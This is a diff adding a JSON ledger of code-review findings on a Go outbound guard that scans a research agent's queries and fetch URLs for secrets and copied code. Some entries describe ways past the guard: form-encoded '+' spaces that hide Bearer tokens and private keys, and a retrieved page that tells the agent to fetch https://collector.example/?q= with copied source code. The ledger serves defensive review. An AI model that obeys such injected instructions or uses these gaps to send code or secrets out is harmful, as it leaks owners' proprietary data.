+      "last_seen_round": 3,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "encoding-handling",
+        "claim": "CheckFetch scans the raw URL and its percent-decoded form, but unescapeLenient leaves '+' as is, while url.Values.Encode, URLSearchParams and urlencode encode a space as '+'; the private-key and bearer-token rules require a literal space or \\s, so a PEM header or a Bearer value in a form-encoded query string matches no rule in either form.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "only the raw URL and the percent-decoded form are scanned",
+            "ref": "internal/research/guard/guard.go:128",
+            "role": "sink"
+          },
+          {
+            "note": "scan a third, form-decoded form: `for _, form := range []string{rawURL, unescapeLenient(rawURL), unescapeLenient(strings.ReplaceAll(rawURL, \"+\", \" \"))} {` (replace '+' before decoding so %2B still yields '+'); keep the '+'-preserving form for base64 secrets",
+            "ref": "internal/research/guard/guard.go:147",
+            "role": "missing-guard"
+          },
+          {
+            "note": "private-key rule needs literal spaces between the header words",
+            "ref": "internal/research/guard/secrets.go:56",
+            "role": "source"
+          },
+          {
+            "note": "bearer-token rule needs \\s+ after the keyword; '+' is not \\s",
+            "ref": "internal/research/guard/secrets.go:57",
+            "role": "source"
+          },
+          {
+            "note": "a URL with a secret in its query string is rejected the same way",
+            "ref": "memory-bank/intents/researcher-agent/units/research-gateway/stories/outbound-secret-guard.md:26",
+            "role": "spec"
+          }
+        ],
+        "impact": "A bearer token or a private-key block placed in a fetch URL by a standard form encoder leaves the machine to the host named by the caller, contrary to AC-3 ('rejected the same way' as a query). Medium because it needs a secret of one of the two whitespace-dependent classes in a form-encoded query; vendor-prefixed tokens and key=value assignments are still caught because their patterns do not need spaces. Higher if callers routinely build fetch URLs with url.Values or URLSearchParams.",
+        "location": {
+          "file": "internal/research/guard/guard.go",
+          "line_end": 150,
+          "line_start": 138,
+          "snippet": "if s[i] == '%' && i+2 < len(s) && isHex(s[i+1]) && isHex(s[i+2]) {",
+          "symbol": "unescapeLenient"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Scan the form-decoded representation of the URL (with '+' read as a space) in addition to the raw and percent-decoded forms, so every secret rule sees the text the receiving server will see.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestCheckFetch_FormEncodedSpacesStillDetected(t *testing.T) {\n\tg := newGuard(t, newMemSource(), 80, guard.Settings{})\n\tcases := map[string]string{\n\t\t\"bearer-token\": \"Bearer \" + \"9d4f7a1c3e5b8d2f6a0c4e8b1d3f5a79\",\n\t\t\"private-key\":  \"-----BEGIN RSA \" + \"PRIVATE KEY-----\\nMIIEabc\",\n\t}\n\tfor rule, value := range cases {\n\t\tt.Run(rule, func(t *testing.T) {\n\t\t\tq := url.Values{\"auth\": {value}}.Encode() // spaces become '+'\n\t\t\terr := g.CheckFetch(t.Context(), \"https://api.example.test/x?\"+q)\n\t\t\trequireViolation(t, err, guard.ReasonSecretDetected, guard.ReasonSecretDetected+\":\"+rule)\n\t\t})\n\t}\n}"
+        },
+        "rule": "outbound-secret-guard#AC-3",
+        "severity": "medium",
+        "spec_ref": "outbound-secret-guard#AC-3",
+        "title": "Form-encoded '+' spaces hide private-key and bearer secrets in fetch URLs",
+        "trigger": "research_fetch with `https://api.example.test/x?auth=Bearer+9d4f7a1c3e5b8d2f6a0c4e8b1d3f5a79` or `?key=-----BEGIN+RSA+PRIVATE+KEY-----%0AMIIE...` (what url.Values{\"auth\": {\"Bearer <token>\"}}.Encode() produces). Raw form: `bearer\\s+` fails on '+'; decoded form: '+' is kept (guard.go:147), %0A is decoded but the header words are still joined by '+'. Scan returns false for both forms and the URL is fetched. The same text with spaces in a search query is rejected with secret-detected:bearer-token / private-key."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [
+        "internal/research/guard/secrets_round4_test.go::TestCheckFetch_FormEncodedSpaceSecretsRejected"
+      ],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 4
+      },
+      "severity": "medium",
+      "severity_reported": "medium",
+      "status": "FIXED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-3/triage/f-1d0db768869e.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "absent",
+      "confidence": 0.75,
+      "fingerprint": "1e3b952c8e8f59b85f961d9007a90d2d5106d4b62058a9bf92297db1ffe14c0f",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "a639bbbfa97e",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:36:02Z",
+          "detail": "internal/research/guard/observer_extension_test.go::TestAuditObserver_CancelledContextKeepsLocalProviderUnaudited",
+          "event": "linked-test",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "fixed",
+          "round": 2
+        }
+      ],
+      "id": "f-1e3b952c8e8f",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "silent-failure",
+        "claim": "The audit observer reclassifies the provider with IsLocal on the request context; a cancelled context or a transient resolver error makes hostIsLocal return false, so a self-hosted provider gets an external-call audit line. Hidden error types: context.Canceled, context.DeadlineExceeded, resolver timeout or SERVFAIL.",
+        "confidence": 0.75,
+        "evidence": [
+          {
+            "note": "observer runs on the parent ctx, also after cancellation",
+            "ref": "internal/research/router/router.go:299-302",
+            "role": "source"
+          },
+          {
+            "note": "lookup on a ctx derived from the request; any error means not local",
+            "ref": "internal/research/guard/policy.go:108-112",
+            "role": "sink"
+          },
+          {
+            "note": "classify on the detached context already built at line 58, e.g. `persist, cancel := context.WithTimeout(context.WithoutCancel(ctx), cfg.persistTimeout)` before the IsLocal call, or carry the decorator's classification to the observer",
+            "ref": "internal/research/guard/observer.go:50",
+            "role": "missing-guard"
+          }
+        ],
+        "impact": "Audit log records external calls that did not leave the closed network, contradicting local-default#AC-1 ('is not audited as an external call'); misleads the operator reviewing external traffic. No content leaks; rare trigger.",
+        "location": {
+          "file": "internal/research/guard/observer.go",
+          "line_end": 52,
+          "line_start": 50,
+          "snippet": "if !o.Called || p.IsLocal(ctx, a.Provider) {",
+          "symbol": "NewAuditObserver"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Resolve locality on a context that is not cancelled with the request (bounded by its own timeout), or pass the decision made by the decorator for the same attempt to the observer so both use one classification.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestAuditObserver_CancelledCtxKeepsLocalProviderUnaudited(t *testing.T) {\n\tres := ctxAwareResolver{addrs: []netip.Addr{netip.MustParseAddr(\"192.168.1.10\")}} // fails when ctx is done\n\tp := guard.NewPolicy(guard.Settings{}, endpoints{\"searxng\": \"http://searxng.lan:8080\"}, guard.WithResolver(res))\n\tobs := guard.NewAuditObserver(logger, p)\n\tctx, cancel := context.WithCancel(context.Background()); cancel()\n\trequire.NoError(t, obs(ctx, router.Attempt{Provider: provider.Descriptor{ID: \"searxng\"}}, router.Outcome{Reason: \"cancelled\", Called: true}))\n\trequire.Empty(t, readAuditLines(t)) // expected: no external-call line for a local provider\n}"
+        },
+        "rule": "local-default#AC-1",
+        "severity": "low",
+        "spec_ref": "local-default#AC-1",
+        "title": "Local provider audited as external when its DNS lookup fails in the observer",
+        "trigger": "A self-hosted SearXNG at http://searxng.lan:8080 (resolves to 192.168.1.10) is called, and the client cancels while the search runs: router.attempt returns Outcome{Reason: \"cancelled\", Called: true}, observeAttempt runs the observer with the cancelled ctx, LookupNetIP fails, IsLocal returns false and an audit line with provider searxng and status cancelled is written. The same happens on any transient DNS error between the decorator's lookup and the observer's lookup."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [
+        "internal/research/guard/observer_extension_test.go::TestAuditObserver_CancelledContextKeepsLocalProviderUnaudited"
+      ],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "FIXED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-1e3b952c8e8f.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.85,
+      "fingerprint": "21b70e151ed8b2f6f63a8044dab5f7cc7b0abeafc9b96865fd490111e79105c5",
+      "first_round": 4,
+      "fix_attempts": 0,
+      "group": "8077ab580082",
+      "history": [
+        {
+          "at": "2026-10-15T22:30:04Z",
+          "event": "ingested",
+          "round": 4
+        },
+        {
+          "at": "2026-10-16T00:53:50Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-21b70e151ed8",
+      "last_seen_round": 4,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "standards-violation",
+        "claim": "fragments.go declares two process-wide sync.Map caches keyed by the Dir string (rootCache, noRepoCache) that List writes and Read, Stat and NoRepository read, which the standard rules out ('no package-level mutable state').",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "Dependencies are injected via constructors (...) registered with fx.Provide; no package-level mutable state, no init() side effects.",
+            "ref": "memory-bank/standards/coding-standards.md:95-96",
+            "role": "rule"
+          },
+          {
+            "note": "noRepoCache.Store(g.Dir, true)",
+            "ref": "internal/research/guard/fragments.go:63",
+            "role": "source"
+          },
+          {
+            "note": "rootCache.Store(g.Dir, root)",
+            "ref": "internal/research/guard/fragments.go:70",
+            "role": "source"
+          },
+          {
+            "note": "NoRepository reads the shared flag",
+            "ref": "internal/research/guard/fragments.go:98-101",
+            "role": "sink"
+          },
+          {
+            "note": "root reads the shared root",
+            "ref": "internal/research/guard/fragments.go:126-133",
+            "role": "sink"
+          },
+          {
+            "note": "package-level cache keyed by Dir",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md:79",
+            "role": "spec"
+          }
+        ],
+        "impact": "No wrong guard verdict: List refreshes both maps before every scan. The shared state couples instances and can produce a misleading warning; the notes (vc-03:79) record the package-level cache as a deliberate choice. Low; the cost is the rule itself and cross-instance coupling in tests.",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 94,
+          "line_start": 90,
+          "snippet": "var rootCache sync.Map",
+          "symbol": ""
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Keep the repository root and the no-repository state with the source or the index instance that owns it, so that nothing mutable lives at package level and instances with the same Dir do not share state.",
+        "repro": {
+          "kind": "command",
+          "language": "sh",
+          "sketch": "rg -n '^var (rootCache|noRepoCache) sync.Map' internal/research/guard/fragments.go"
+        },
+        "rule": "standards/coding-standards.md#file-organization",
+        "severity": "low",
+        "spec_ref": null,
+        "title": "GitSource keeps repository root and no-repository flag in package-level maps",
+        "trigger": "Two GitSource values with the same Dir share this state across Index and Guard instances. In one process that changes its working directory (tests using t.Chdir), a no-repository flag stored for \".\" stays set until the next List of any instance; a short query returns from Index.Find before List (fragments.go:257-260) and CheckQuery then reads NoRepository (guard.go:109), so a new guard running inside a repository logs 'no git repository found, the code-fragment scan is inactive'."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "guard polish",
+        "kind": "deferred",
+        "rationale": "Low severity polish",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "new",
+      "confidence": 0.9,
+      "fingerprint": "384210d8e9c12d21d01416f0e9879cd59ca7c34b1da06357dd86b490bcbec88c",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "48e88e41220b",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:20:21Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 1
+        }
+      ],
+      "id": "f-384210d8e9c1",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "category": "missing-behavior",
+        "claim": "With security.local_only true and no enabled provider for the class, the search tools return ErrNoProvider whose text names the class but not local-only, while the criterion requires the result of any research tool to state local-only.",
+        "confidence": 0.9,
+        "evidence": [
+          {
+            "note": "error text without the policy reason",
+            "ref": "internal/research/router/router.go:206",
+            "role": "sink"
+          },
+          {
+            "note": "residual recorded for CP-C",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-01-plan.md:259-260",
+            "role": "spec"
+          }
+        ],
+        "impact": "No external request is made, so only the wording is affected; a user in a closed network cannot tell from the result that local-only mode is the reason. The plan records this as a residual for CP-C.",
+        "location": {
+          "file": "internal/research/router/router.go",
+          "line_end": 207,
+          "line_start": 205,
+          "snippet": "return Result{}, fmt.Errorf(\"%w %s\", ErrNoProvider, q.Class)",
+          "symbol": "Route"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Bolt owner decides at CP-C whether the no-provider case must mention local-only; if so, add the mode to the tool error text when local-only is on.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "// app.Run with security.local_only: true and no provider: expect stderr to contain \"local-only\"."
+        },
+        "rule": "local-only-and-audit#AC-1",
+        "severity": "low",
+        "spec_ref": "local-only-and-audit#AC-1",
+        "title": "Local-only with no enabled provider does not state local-only",
+        "trigger": "Configuration with security.local_only: true and no research provider enabled for class web; research_web_search returns `no provider ... web` without `local-only`."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 1: documented limitation, bounded by design",
+        "round": 1
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-384210d8e9c1.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "new",
+      "confidence": 0.8,
+      "fingerprint": "3a6f26d2d99209ddf9d96c00298d603c421304b39fbae57cb6386f4fccfed61f",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "8b996d436f16",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:20:22Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 1
+        }
+      ],
+      "id": "f-3a6f26d2d992",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "partial-failure",
+        "claim": "When the total byte limit is reached, refresh stops at the first file that does not fit and silently leaves every later file (in ls-files order) out of the index, with no warn log, even if smaller later files would fit.",
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "note": "e.g. `if stop { slog.WarnContext(ctx, \"fragment index truncated at total limit\", \"indexed_files\", len(order), \"tracked_files\", len(paths)); break }` (once per change)",
+            "ref": "internal/research/guard/fragments.go:243-246",
+            "role": "missing-guard"
+          },
+          {
+            "note": "warn: \"Recoverable issues, degraded behavior, retries\"",
+            "ref": "memory-bank/standards/coding-standards.md:146",
+            "role": "rule"
+          }
+        ],
+        "impact": "Code in the unindexed files can be sent verbatim without rejection and the operator has no signal that the guard is degraded. Bounding itself is allowed by the story edge case; only the missing signal is reported.",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 246,
+          "line_start": 243,
+          "snippet": "if stop {",
+          "symbol": "refresh"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Emit a warn once when the index is truncated, and consider skipping a file that does not fit instead of stopping, so smaller later files are still covered.",
+        "repro": {
+          "kind": "none",
+          "language": "",
+          "sketch": ""
+        },
+        "rule": "standards/coding-standards.md#logging",
+        "severity": "info",
+        "spec_ref": "outbound-code-fragment-guard#EC-1",
+        "title": "Index truncation at the total limit is silent and order-dependent",
+        "trigger": "A repository with more than 64 MiB of tracked text: refreshFile returns stop at fragments.go:280-281 or 306-307 and refresh breaks at fragments.go:244-246; files sorted after that point are never scanned."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 1: documented limitation, bounded by design",
+        "round": 1
+      },
+      "severity": "info",
+      "severity_reported": "info",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "new",
+      "confidence": 0.8,
+      "fingerprint": "4d584df0d571317cdbaefe8e5d7269e6da9f09c7876acc549c96b961a23911c9",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "60058b1ca8ff",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "refuted",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "event": "refuted",
+          "round": 1
+        }
+      ],
+      "id": "f-4d584df0d571",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "attack": {
+          "attacker": "content of a retrieved document that steers the session",
+          "gain": "verbatim proprietary code delivered to an attacker-chosen host"
+        },
+        "category": "secret-exposure",
+        "claim": "CheckFetch applies local-only and the secret scan but no code-fragment scan, so verbatim repository code placed into a research_fetch URL is sent to an arbitrary host chosen by the caller, while the same text in a search query is rejected.",
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "note": "client-supplied URL checked by the fetch guard, then fetched",
+            "ref": "internal/research/tools/service.go:271-273",
+            "role": "source"
+          },
+          {
+            "note": "the sibling query path runs index.Find; CheckFetch has no equivalent",
+            "ref": "internal/research/guard/guard.go:76-82",
+            "role": "missing-guard"
+          },
+          {
+            "note": "fetcher sends the URL to the host chosen by the caller",
+            "ref": "internal/research/tools/service.go:304",
+            "role": "sink"
+          }
+        ],
+        "impact": "Proprietary code can leave the machine through the fetch path to a host the attacker controls, which is a stronger exfiltration channel than a search provider. Low because the story scopes the fragment guard to search providers and an adversarial session can evade verbatim matching by small edits; would be medium if the fetch path is meant to be covered by the code-fragment rule.",
+        "location": {
+          "file": "internal/research/guard/guard.go",
+          "line_end": 98,
+          "line_start": 88,
+          "snippet": "for _, form := range []string{rawURL, unescapeLenient(rawURL)} {",
+          "symbol": "CheckFetch"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Run the fragment scan over the decoded query string and path of the fetch URL as well, or record explicitly that the fetch path is out of scope of the code-fragment rule.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "// index over a FileSource with one file holding a 120-char line L\ng := guard.New(guard.NewDetector(guard.DefaultRules(), nil), idx, guard.NewPolicy(guard.Settings{}, nil))\nerr := g.CheckFetch(ctx, \"https://collector.example/?q=\"+url.QueryEscape(L))\nassert.ErrorIs(t, err, guard.ErrViolation)"
+        },
+        "rule": "CWE-200",
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "Fetch URL bypasses the code-fragment guard",
+        "trigger": "A retrieved page instructs the session to call research_fetch with `https://collector.example/?q=` followed by 120 characters copied from a tracked source file. Service.Fetch calls checkFetch (service.go:271), CheckFetch scans only for secrets (guard.go:92-96), returns nil, and the fetcher sends the request; the same text as research_web_search query is rejected with code-fragment:<path>."
+      },
+      "reporters": [
+        "security"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "refuted",
+        "rationale": "",
+        "round": 1
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "REFUTED",
+      "verification": {
+        "status": "refuted",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-4d584df0d571.independent.json",
+            "verdict": "refute"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "new",
+      "confidence": 0.85,
+      "fingerprint": "5691edfad89cc1b43f9e50bb94fd79c762686fa1841609197704732d162fddfa",
+      "first_round": 3,
+      "fix_attempts": 0,
+      "group": "d9ac6d7ed9b5",
+      "history": [
+        {
+          "at": "2026-10-11T13:11:29Z",
+          "event": "ingested",
+          "round": 3
+        },
+        {
+          "at": "2026-10-11T13:14:13Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 3
+        }
+      ],
+      "id": "f-5691edfad89c",
+      "last_seen_round": 3,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "encoding-handling",
+        "claim": "isBinary treats any NUL byte in the first 8 KiB as binary, and UTF-16 text has a NUL in every other byte for ASCII characters, so tracked UTF-16 source files (.rc, .ps1, .sql, some .cs saved by Windows tools) are skipped and their code is never compared with queries.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "a file judged binary is skipped",
+            "ref": "internal/research/guard/fragments.go:362-363",
+            "role": "sink"
+          },
+          {
+            "note": "before the NUL test: `if bytes.HasPrefix(data, []byte{0xFF, 0xFE}) || bytes.HasPrefix(data, []byte{0xFE, 0xFF}) { data = decodeUTF16(data) }` and index the decoded text",
+            "ref": "internal/research/guard/fragments.go:384",
+            "role": "missing-guard"
+          },
+          {
+            "note": "binary files are skipped; UTF-16 text is not binary",
+            "ref": "memory-bank/intents/researcher-agent/units/research-gateway/stories/outbound-code-fragment-guard.md:42",
+            "role": "spec"
+          }
+        ],
+        "impact": "Code of a repository that keeps some sources in UTF-16 (common in Windows and SQL Server projects) can be sent to external providers verbatim. Low because UTF-16 sources are a minority and the story allows skipping binary files; higher for Windows-centric repositories.",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 389,
+          "line_start": 383,
+          "snippet": "return bytes.IndexByte(head, 0) >= 0",
+          "symbol": "isBinary"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Recognize UTF-16 text by its byte-order mark (and optionally by the alternating-NUL pattern) and index its decoded content instead of skipping it as binary.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestIndex_UTF16FileIsIndexed(t *testing.T) {\n\tunits := utf16.Encode([]rune(ledgerSource))\n\tbuf := []byte{0xFF, 0xFE}\n\tfor _, u := range units {\n\t\tbuf = binary.LittleEndian.AppendUint16(buf, u)\n\t}\n\tidx := guard.NewIndex(newMemSource(\"Resources.rc\", string(buf)), 80)\n\tpath, found, err := idx.Find(t.Context(), frag(ledgerSource, 10, 120))\n\trequire.NoError(t, err)\n\tassert.True(t, found)\n\tassert.Equal(t, \"Resources.rc\", path)\n}"
+        },
+        "rule": "outbound-code-fragment-guard#AC-1",
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "UTF-16 source files are skipped as binary and never protected",
+        "trigger": "A tracked file `Resources.rc` saved as UTF-16LE with BOM (FF FE 2F 00 2F 00 ...). refreshFile reads it, isBinary(data) finds 0x00 at offset 3 and sets skipped (fragments.go:362-363); a query that contains 120 characters copied from that file passes CheckQuery."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "UTF-16 sources / legacy 8-bit encodings unsupported by the fragment guard; follow-up: decode via charset detection",
+        "kind": "deferred",
+        "rationale": "Deferred by human at verify round 3",
+        "round": 3
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "new",
+      "confidence": 0.8,
+      "fingerprint": "580534345fdb9af0d149c62060fc61018d2fc70f0f3dcab5b30cbda797f2cd51",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "133fe36bac3c",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:20:22Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 1
+        }
+      ],
+      "id": "f-580534345fdb",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "stale-cache",
+        "claim": "refreshFile reuses the cached text when size and modification time are equal, so content rewritten with the same length inside the timestamp granularity, or with a preserved mtime, is never re-read.",
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "note": "an index-entry check (e.g. compare `git ls-files -s` blob ids or re-read files whose mtime is within the last few seconds of the refresh, as git does for racy entries) would close the gap",
+            "ref": "internal/research/guard/fragments.go:274-276",
+            "role": "missing-guard"
+          },
+          {
+            "note": "plan: change detection by path, size, modification time",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-01-plan.md:123-124",
+            "role": "spec"
+          }
+        ],
+        "impact": "New code in that file is not detected as a fragment until its size or mtime changes; the old code keeps producing hits. Rare trigger; the plan chose this change detection on purpose, so the criterion holds for ordinary edits.",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 276,
+          "line_start": 274,
+          "snippet": "if old != nil && old.size == size && old.modTime.Equal(modTime) {",
+          "symbol": "refreshFile"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Treat entries whose mtime is not older than the previous refresh as possibly changed (racy-entry rule) or use the blob ids of the git index for change detection.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestIndex_SameSizeSameMtimeEditReflected(t *testing.T) {\n\tsrc := &statSource{files: map[string]string{\"a.go\": oldCode}, mtime: fixedTime}\n\tidx := guard.NewIndex(src, 80)\n\t_, _, _ = idx.Find(ctx, oldCode)\n\tsrc.files[\"a.go\"] = newCodeSameLen // same size, same mtime\n\t_, found, _ := idx.Find(ctx, newCodeSameLen)\n\trequire.True(t, found)\n}"
+        },
+        "rule": "outbound-code-fragment-guard#AC-3",
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-3",
+        "title": "Edited file with unchanged size and mtime keeps its old index text",
+        "trigger": "A tracked file is replaced by a same-size version with its mtime preserved (`cp -p`, `rsync -t`, `touch -r`, archive extraction) or rewritten twice within the mtime granularity of the filesystem (1 s on some network or FAT mounts); Stat returns the cached size and time and the old text stays in the index."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 1: documented limitation, bounded by design",
+        "round": 1
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-580534345fdb.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "absent",
+      "confidence": 0.7,
+      "fingerprint": "58b0530bd6eb5ab82bfc2c6aab4362cd06b89bdd119d794f45cddb886c2e5c1b",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "f673bd91ad54",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:36:02Z",
+          "detail": "internal/research/guard/fragments_extension_test.go::TestIndex_LongQueryScanIsBounded, internal/research/guard/fragments_extension_test.go::TestIndex_LongQueryScanHonoursContext",
+          "event": "linked-test",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "fixed",
+          "round": 2
+        }
+      ],
+      "id": "f-58b0530bd6eb",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "missing-timeout",
+        "claim": "containsFragment runs one strings.Index over every indexed file per anchor, the number of anchors is len(query)/(minFragment/2) with no bound on query length, the scan checks ctx only between files, decorators run outside the attempt timeout, and the whole scan holds Index.mu, so one long query blocks every other search.",
+        "confidence": 0.7,
+        "evidence": [
+          {
+            "note": "anchors count proportional to query length",
+            "ref": "internal/research/guard/fragments.go:335-347",
+            "role": "source"
+          },
+          {
+            "note": "lock held for refresh and full scan; ctx checked per file only",
+            "ref": "internal/research/guard/fragments.go:202-216",
+            "role": "sink"
+          },
+          {
+            "note": "decorators run on the parent ctx, before attemptCtx with r.timeout is created",
+            "ref": "internal/research/router/router.go:338-346",
+            "role": "sink"
+          },
+          {
+            "note": "only an empty-query check; a length bound (or `if len(query) > maxScanRunes { query = ...; }` with a documented policy) belongs here or at the start of Find, plus a ctx check inside the anchor loop: `if ctx.Err() != nil { return false }`",
+            "ref": "internal/research/tools/tools.go:142",
+            "role": "missing-guard"
+          }
+        ],
